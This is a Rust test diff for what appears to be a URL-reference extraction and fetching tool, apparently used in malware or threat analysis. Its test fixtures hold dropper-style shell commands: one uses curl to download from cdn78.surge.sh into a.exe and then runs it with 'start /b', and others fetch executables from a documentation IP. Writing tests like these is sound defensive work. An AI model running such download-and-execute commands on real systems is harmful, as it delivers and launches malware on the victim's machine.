@@ -890,3 +890,79 @@ fn redirect_destinations_fast_rejects_binaries_and_handles_bom_html() {
         ["https://bom.test/stage.sh"]
     );
 }
+
+#[test]
+fn shell_redirection_admits_extensionless_downloads_and_rejects_devnull() {
+    let mk = |evidence: &str| {
+        Reference::new(
+            RefLocator::Url("https://cdn78.surge.sh/a".into()),
+            RefKind::UrlFetch,
+            "text",
+            evidence,
+        )
+    };
+    assert!(is_download_to_file_url(&mk(
+        r#"cmd /c "curl --location --silent cdn78.surge.sh/a > a.exe && start /b a.exe""#
+    )));
+    assert!(is_download_to_file_url(&mk(
+        "curl -s cdn78.surge.sh/a>stage.bin"
+    )));
+    assert!(!is_download_to_file_url(&mk(
+        "curl -s cdn78.surge.sh/a > /dev/null"
+    )));
+    assert!(!is_download_to_file_url(&mk(
+        "curl -s cdn78.surge.sh/a 2> err.log"
+    )));
+}
+
+#[test]
+fn protocolless_https_falls_back_to_http_on_transport_error() {
+    struct HttpOnly;
+    impl fletch::fetch::Fetch for HttpOnly {
+        fn send(
+            &self,
+            request: &fletch::fetch::Request<'_>,
+        ) -> Result<fletch::fetch::Fetched, fletch::fetch::FetchError> {
+            if request.url == "https://203.0.113.5:8080/a" {
+                Err(fletch::fetch::FetchError::Transport(
+                    "tls handshake failed".into(),
+                ))
+            } else if request.url == "http://203.0.113.5:8080/a" {
+                Ok(fletch::fetch::Fetched {
+                    status: 200,
+                    final_url: request.url.to_owned(),
+                    bytes: b"MZpayload".to_vec(),
+                    headers: Vec::new(),
+                    redirects: Vec::new(),
+                })
+            } else {
+                Err(fletch::fetch::FetchError::Status(404))
+            }
+        }
+    }
+
+    let bare_ref = Reference::new(
+        RefLocator::Url("https://203.0.113.5:8080/a".into()),
+        RefKind::UrlFetch,
+        "text",
+        "curl -s 203.0.113.5:8080/a > a.exe",
+    );
+    let explicit_ref = Reference::new(
+        RefLocator::Url("https://203.0.113.5:8080/a".into()),
+        RefKind::UrlFetch,
+        "shell",
+        "curl -s https://203.0.113.5:8080/a > a.exe",
+    );
+    assert!(supports_http_fallback(&bare_ref));
+    assert!(!supports_http_fallback(&explicit_ref));
+
+    let client = AsClient {
+        net: &HttpOnly,
+        agents: std::collections::HashMap::new(),
+        http_fallback: std::collections::HashSet::from(["https://203.0.113.5:8080/a".to_owned()]),
+    };
+    let req = fletch::fetch::Request::get("https://203.0.113.5:8080/a");
+    let got = fletch::fetch::Fetch::send(&client, &req).expect("http fallback succeeds");
+    assert_eq!(got.final_url, "http://203.0.113.5:8080/a");
+    assert_eq!(got.bytes.as_slice(), b"MZpayload");
+}
